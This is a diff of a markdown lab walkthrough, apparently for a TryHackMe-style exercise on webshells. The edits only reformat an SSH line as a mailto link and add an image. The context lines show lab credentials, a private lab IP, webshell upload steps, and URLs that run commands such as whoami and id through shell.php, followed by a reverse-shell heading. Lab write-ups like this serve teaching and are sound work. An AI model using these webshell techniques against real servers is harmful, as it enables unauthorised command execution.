@@ -14,7 +14,7 @@ Password: TryH4ckM3!
 
 IP address: 10.48.165.111
 
-Connection via SSH: ssh shell@10.48.165.111
+Connection via SSH: ssh [shell@10.48.165.111](mailto:shell@10.48.165.111)
 
 The web server for webshell uploads is accessible at [http://10.48.165.111](http://10.48.165.111).
 
@@ -107,6 +107,8 @@ Navigate to [http://10.48.165.111](http://10.48.165.111) and upload shell.php us
 [http://10.48.165.111/uploads/shell.php?cmd=whoami](http://10.48.165.111/uploads/shell.php?cmd=whoami)
 
 [http://10.48.165.111/uploads/shell.php?cmd=id](http://10.48.165.111/uploads/shell.php?cmd=id)
+
+![image.png](/assets/images/image-11.png)
 
 4\. Reverse Shell via Webshell
 
